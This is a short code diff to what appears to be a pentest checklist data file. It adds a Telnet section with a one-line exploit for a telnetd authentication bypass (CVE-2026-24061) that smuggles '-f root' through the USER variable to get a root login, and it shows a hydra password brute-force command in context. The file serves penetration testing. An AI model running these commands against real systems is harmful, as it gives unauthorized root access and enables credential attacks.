@@ -104,6 +104,17 @@ hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e nsr 
                 code_language: bash,
             },
         ]
+    },    {
+        chapter: "Telnet (23)",
+        checks: [
+            {
+                title: "general checks Telnet",
+                description: "Pentesting Telnet",
+                code: `##### REFERENCE: https://hacktricks.wiki/en/network-services-pentesting/pentesting-telnet.html
+# 1. CVE-2026-24061 - GNU Inetutils telnetd auth bypass (Critical)
+USER='-f root' telnet -a {{RHOST}}`
+            },
+        ]
     },
     {
         chapter: "SMTP (25, 465, 587)",
